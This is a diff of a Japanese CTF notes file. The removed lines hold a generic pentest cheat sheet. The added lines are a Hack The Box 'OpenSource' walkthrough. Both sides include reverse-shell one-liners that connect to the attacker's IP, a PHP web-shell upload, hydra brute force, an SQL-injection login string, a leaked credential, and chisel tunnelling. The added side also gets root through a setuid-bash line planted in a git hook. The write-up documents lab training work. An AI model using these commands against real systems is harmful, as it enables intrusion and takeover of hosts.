@@ -1,30 +1,8 @@
-# Machine - Templeto
+# Machine - opensource
 
-イントロのマシン
-
-　Step0：
-
-　　ターゲットドメインの確定->paper.htb
-
-　Step1：
-
-　　サブドメインの列挙 -> office.paper, chat.office.paper
-　　
-　Step2：
-
-　　エンドポイントの抽出
-
-　Step3：
-
-　　パラメータの抽出
-
-　Step4：
-
-　　スキャンの開始
-　　
 ## port scan
 
-#ポート80 は #httpd 
+HTTP, SSH, 3000(謎)の３つが空いている。
 
 ```text
 nmap -sV -sC -Pn opensource.htb
@@ -147,10 +125,10 @@ meruneru@[9:57:18]:~/program/ctf/htb/opensource/source% git diff ee9d9f1ef9156c7
 +}
 ...
 ```
-http.proxyより、ID: dev01, PW:Soulless_Developerらしい。
+http.proxyより、ID: dev01, PW:Soulless_Developer#2022らしい。
 
-
-##　views.pyを置き換え
+## Foothold
+## views.pyを置き換え
 
 コマンドをサーバ上で実行させるため、サーバ上のviews.pyを都合のいいように置き換える。
 
@@ -180,6 +158,7 @@ SSLを使わないget/postの場合、verify=Falseとすること。
 > Requests can also ignore verifying the SSL certificate if you set `verify` to False:
 https://requests.readthedocs.io/en/latest/user/advanced/
 
+下記スクリプトでサーバ側にコマンドを送れるようになった。
 
 ```
 import requests
@@ -215,225 +194,93 @@ while 1:
 ```
 
 
-__import__('os').popen('whoami').read();
+## リバースシェルを取得
 
-- private_bits
-```
-┌──(kali㉿kali)-[~]
-└─$ cat /sys/class/net/eth0/address
-02:42:ac:11:00:05
+[Reverseshell](https://www.revshells.com/)を取得する。
 
->>> print(0x0242ac110005)
-2485377892357
-
-
------
-┌──(kali㉿kali)-[~]
-└─$ cat /proc/sys/kernel/random/boot_id
-0859fd53-ef96-4924-8a48-1ba37afb764c
-            
-$ cat /proc/self/cgroup 
-http://opensource.htb/cmd?cmd=cat /proc/self/cgroup 
-12:memory:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-11:devices:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-10:pids:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-9:rdma:/
-8:hugetlb:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-7:cpuset:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-6:perf_event:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-5:net_cls,net_prio:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-4:blkio:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-3:freezer:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-2:cpu,cpuacct:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-1:name=systemd:/docker/f21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-0::/system.slice/snap.docker.dockerd.service
-                                                
+```local
+nc -lvnp 4242
 ```
 
-0859fd53-ef96-4924-8a48-1ba37afb764cf21495246fb224b86b44d79d737b662093cd06ab0c48ee6624bf355a57dfaa58
-100-738-849
-
-
-
-
-
-
-### FTPに繋いでみる。
-
-```text
-┌──(kali㉿kali)-[~/htb/Crocodile]
-└─$ ftp crocodile.htb                                                         
+```Server
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.10.14.35",4242));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("sh")'
 ```
 
-### MySQLに繋いでみる。
-```text
-$mysql -u root -h 10.129.182.210
+サーバ内を色々みたが、フラグは見つからなかった。
+nmapでポート3000が空いていたため、そこを確認すると
+Gitiaというサービスが動いている事がわかる。
+ただし、そのサービスはサーバを介してでしか、アクセスできない。
+
+#chisel [chisel](https://github.com/jpillora/chisel/releases) を使うことで、サーバをプロキシとしてローカルマシンから接続できる。
+[chisel_1.7.7_linux_amd64.gz](https://github.com/jpillora/chisel/releases/download/v1.7.7/chisel_1.7.7_linux_amd64.gz)をダウンロード＆解答し、サーバにアップロードする。
+
+```local
+$ chisel server --reverse --port 8000
 ```
 
-### RemoteDesctopに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $xfreerdp /v:10.129.185.113 /cert:ignore /u:Administrator
+```server
+# chmod +x ./chisel
+# ./chisel client <local Machine IP>:8000 R:3000:172.17.0.1:3000
 ```
 
-### SMBに繋いでみる。
-```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
+上記でchiselの通信路は確立する。
+あとは、ローカルマシンのブラウザで```http://localhost:3000/```にアクセスすれば、Gitiaにアクセスできる。
 
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
+ID: dev01, PW:Soulless_Developer#2022　でログインできる。
 
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
+![[Pasted image 20220828130712.png]]
 
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
-
+リポジトリにはサーバのssh鍵があった。
+リポジトリをダウンロードして、その秘密鍵を使ってアクセスしてみる。
+```local
+$ ls                                                                                                                                            
+authorized_keys  id_rsa  id_rsa.pub                                                                                                               
+                                                                        
+$ ssh dev01@10.10.11.164 -i id_rsa 
 ```
+dev01としてログインでき、user.txtを発見した。
 
-### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
-
-```text
-┌──(kali㉿kali)-[~/tool/impacket]
-└─$ psexec.py administrator:@10.129.59.146
-                                                       
-```
-
-### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
-```text
-username: admin '#
-password: tekitou
-```
-
-### ブラウザにログインして、それっぽいID/PWで試し見る
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
-
-```
-┌──(kali㉿kali)-[~/htb/markup]
-└─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
-
-Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-11-22 09:05:29
-[DATA] max 16 tasks per 1 server, overall 16 tasks, 50 login tries (l:5/p:10), ~4 tries per task
-[DATA] attacking http-post-form://10.129.95.225:80/:username=^USER^&password=^PASS^:Wrong Credentials
-[80][http-post-form] host: 10.129.95.225   login: admin   password: password
-1 of 1 target successfully completed, 1 valid password found
-Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2021-11-22 09:05:35
-
-```
-
-```text
-admin:admin
-guest:guest
-user:user
-root:root
-administrator:password
-```
-
-[The top 10 most common passwords list 2021](https://cybernews.com/best-password-managers/most-common-passwords/) を試し見る。
-```text
-123456
-123456789
-qwerty
-password
-12345
-qwerty123
-1q2w3e
-12345678
-111111
-1234567890
-```
-
-### ソフトバージョンをもとに、github等で脆弱性まとめがないか
-
-### mfsconsole関連で攻撃方法がないか調べてみる。
-
-## Foothold
-### Reverse shellを試してみる。
-ローカルマシン側で #netcat でリッスンさせる。
-```text
-//ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
-```
-
-
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
-
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
-
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
-
-### 使いやすいシェル
-
-```
-python3 -c'import pty;pty.spawn("/bin/bash")'
-```
 
 ## 管理者権限を取得
 
-### LinPEAS
-
-権限昇格のための情報を収集する #LinPEAS [github](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS) を実行する。
-
-strapiサーバにはDNSがないので、kaliローカルに置いたファイルをwgetしてもっていく。
-
-```
-kali $ wget https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/linpeas.sh
-
-kali $ python3 -m http.server 8000
-
-strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
-strapi@horizontall:/tmp$ chmod +x linpeas.sh
-strapi@horizontall:/tmp$ ./linpeas.sh
-
+サーバでは定期的に自動コミットがされている模様。
+そのコマンドはroot権限で行われている。
+```server
+dev01@opensource:~$ps aux
+root     29098  0.0  0.1  18280  4116 ?        S    Aug27   0:00 git commit -m Backup for 2022-08-27
+root     29099  0.0  0.0   4636   776 ?        S    Aug27   0:00 /bin/sh .git/hooks/pre-commit
 ```
 
-```
-# Output to file
-./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
-less -r /dev/shm/linpeas.txt #Read with colors
-```
-
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
-
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
-
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
-
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
+### gitで権限昇格
 [GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+
+.git/hooks/　以下にはgitの各アクションに関連づいたシェルスクリプトがある。
+pre-commitはコミット直前に実行されるシェルスクリプトなので、
+そこに/bin/bashの権限をイジる修正を行う。
+
+```
+dev01@opensource:~$ echo "chmod u+s /bin/bash" >> ~/.git/hooks/pre-commit
+dev01@opensource:~$ chmod +x ~/.git/hooks/pre-commit
+
+dev01@opensource:~/.git/hooks$ ls -l /bin/bash
+-rwsr-xr-x 1 root root 1113504 Apr 18 15:08 /bin/bash
+dev01@opensource:~/.git/hooks$ bash -p
+bash-4.4#
+```
+
+```bash -p``` means following.
+```bash
+-p:
+   Turn on privileged mode.  In this mode, the `$BASH_ENV' and
+      `$ENV' files are not processed, shell functions are not
+      inherited from the environment, and the `SHELLOPTS',
+      `BASHOPTS', `CDPATH' and `GLOBIGNORE' variables, if they
+      appear in the environment, are ignored.  If the shell is
+      started with the effective user (group) id not equal to the
+      real user (group) id, and the `-p' option is not supplied,
+      these actions are taken and the effective user id is set to
+      the real user id.  If the `-p' option is supplied at startup,
+      the effective user id is not reset.  Turning this option off
+      causes the effective user and group ids to be set to the real
+      user and group ids.
+```
